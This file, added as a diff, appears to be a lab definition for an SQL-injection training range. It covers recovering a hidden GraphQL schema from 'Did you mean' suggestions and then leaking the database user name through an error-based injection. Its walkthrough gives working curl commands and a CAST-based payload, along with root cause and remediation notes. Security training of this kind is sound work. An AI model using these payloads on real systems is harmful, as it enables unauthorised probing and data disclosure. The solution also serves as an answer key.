@@ -1,0 +1,103 @@
+# GQL-07 — Stock audit with introspection off
+# Lab data for SQLi Range. The academy and the shop load the catalogue from these files; validators,
+# exploits and the vulnerable/secure implementations stay in services/nexamart.
+# Text fields may contain authored HTML. Placeholders filled per instance: {collab}, {marker},
+# {threshold}, {cap}.
+id: GQL-07
+order: 47
+title: Stock audit with introspection off
+category: graphql-api
+technique: error
+api: graphql
+difficulty: Advanced
+engine: postgres
+optional: false
+cwe:
+- CWE-89
+- CWE-209
+summary: Introspection is off, but the server's "Did you mean…?" suggestions still reveal the schema.
+scenario: In this deployment the GraphQL API has introspection switched off. The validator still suggests names for fields
+  you mistype, and the schema still has the stock-audit query the operations team uses, which the web client never calls.
+  It concatenates the warehouse code and returns the database's error text in the GraphQL error.
+objective: Make a GraphQL error disclose the name of the database account the shop connects as.
+application:
+  feature: graphql.stock_audit
+  feature_name: NexaMart Next GraphQL stockAudit (introspection off)
+  route: POST /graphql (stockAudit)
+  parameter: warehouse (argument of an unlisted field)
+  query_context: String literal in WHERE s.kind = 'distribution' AND s.code = '…'; detailed errors enabled
+  verbose_errors: true
+  entry_point: /graphql
+completion:
+  validator: error_discloses_db_user
+  condition: A database error message disclosed this lab's database account name.
+  evidence: The error text of the stock-audit query is checked for the lab account's name, which you could not have typed
+    yourself.
+prerequisites:
+- curl, or the shop's query explorer at <code>/next/explorer</code>.
+- ERR-01 helps.
+learning_objectives:
+- Recover a schema from field suggestions when introspection is disabled.
+- Use PostgreSQL type-conversion errors to read a value.
+accounts: []
+hints:
+- '<code>__schema</code> is refused here. Guess the operations query''s name: a near miss such as <code>stock_audit</code>
+  gets a "Did you mean" answer.'
+- 'Leave out the required argument and ask for a subfield that almost exists, such as <code>skus</code>: the errors name
+  what is expected.'
+- In PostgreSQL, <code>CAST(current_user::text AS int)</code> fails with the user name in the message.
+solution:
+  walkthrough:
+  - text: 'Launch the lab and copy the shop tab''s <code>nexamart_session</code> cookie. Every request below sends it: without
+      it the API answers from the live store, not your lab. (If you sign in later, copy the cookie again: signing in changes
+      it.)'
+    code: |-
+      SHOP=http://127.0.0.1:8380
+      C='nexamart_session=<your cookie value>'
+  - text: 'Introspection is refused:'
+    code: |-
+      curl -s -b "$C" -H 'Content-Type: application/json' --data-binary @- "$SHOP/graphql" <<'JSON'
+      {"query": "{ __schema { queryType { fields { name } } } }"}
+      JSON
+  - text: 'Guess a near miss: the error suggests <code>stockAudit</code>. Leave out its argument and guess a subfield: the
+      errors name <code>warehouse</code> of type <code>String!</code> and suggest <code>sku</code>:'
+    code: |-
+      curl -s -b "$C" -H 'Content-Type: application/json' --data-binary @- "$SHOP/graphql" <<'JSON'
+      {"query": "{ stock_audit }"}
+      JSON
+      curl -s -b "$C" -H 'Content-Type: application/json' --data-binary @- "$SHOP/graphql" <<'JSON'
+      {"query": "{ stockAudit { skus } }"}
+      JSON
+  - text: 'Distribution centres have codes like <code>DC-EDI</code>. Make the condition fail on a conversion of the current
+      user:'
+    code: |-
+      curl -s -b "$C" -H 'Content-Type: application/json' --data-binary @- "$SHOP/graphql" <<'JSON'
+      {"query": "{ stockAudit(warehouse: \"x' OR 1=CAST(current_user::text AS int)--\") { sku } }"}
+      JSON
+  - text: 'The error reads <code>invalid input syntax for type integer: "nx_…"</code>: the database account. Solved.'
+source_to_sink:
+- 'Source: warehouse (argument of an unlisted field) — sent to POST /graphql (stockAudit).'
+- 'Feature: NexaMart Next GraphQL stockAudit (introspection off).'
+- Introspection is disabled for this lab instance (NoSchemaIntrospectionCustomRule); field suggestions are not.
+- While this lab runs in vulnerable mode the resolver dispatches to stock_audit() in vulnerable/api_graphql.py; otherwise
+  the parameterised stock_audit() in repositories/api.py runs.
+- 'Sink: the value is concatenated into the SQL text (String literal in WHERE s.kind = ''distribution'' AND s.code = ''…'';
+  detailed errors enabled) and executed by Database.raw() on PostgreSQL 16, as this lab''s own least-privilege account.'
+- 'Observed: A database error message disclosed this lab''s database account name.'
+root_cause: 'The resolver builds its SQL statement by inserting the warehouse code into the query text, and its errors include
+  the database''s message (CWE-209). Turning introspection off did not hide the field: validation errors suggest field and
+  argument names to anyone who guesses close enough.'
+remediation: 'Bind the warehouse code as a driver parameter, as stock_audit() in repositories/api.py does, and return generic
+  errors with a reference. Put staff-only fields behind authorisation instead of relying on a hidden schema; switch suggestions
+  off too if the schema must stay private. Defence in depth: a least-privilege database account per application and statement
+  timeouts.'
+reset:
+  procedure: drops this lab's database and its database account, clones a fresh copy from the PostgreSQL 16 template, creates
+    a new least-privilege account and writes newly randomised secrets. The instance's generation number goes up, so any
+    shop session still bound to the old instance is signed out. Your progress record (solved before, hints, solution viewed)
+    is kept.
+code:
+  vulnerability: NXV-GQL-07
+  vulnerable: nexamart.storefront.vulnerable.api_graphql.stock_audit
+  secure: nexamart.storefront.repositories.api.stock_audit
+regression_test: tests/test_labs.py::x_gql07
